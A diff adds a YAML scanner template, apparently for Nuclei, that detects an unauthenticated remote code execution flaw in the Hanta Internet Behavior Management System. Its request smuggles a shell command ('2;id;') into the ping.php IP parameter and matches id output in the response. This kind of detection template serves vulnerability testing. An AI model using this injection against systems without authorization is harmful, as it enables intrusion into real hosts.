@@ -1,0 +1,28 @@
+id: hanta-rce
+info:
+  name: Hanta Internet Behavior Management System - Remote Code Execution
+  severity: high
+  tags:
+  - hanta
+  - rce
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/dgn/dgn_tools/ping.php?ipdm=2;id;'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=([0-9(a-z)]+) gid=([0-9(a-z)]+)
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
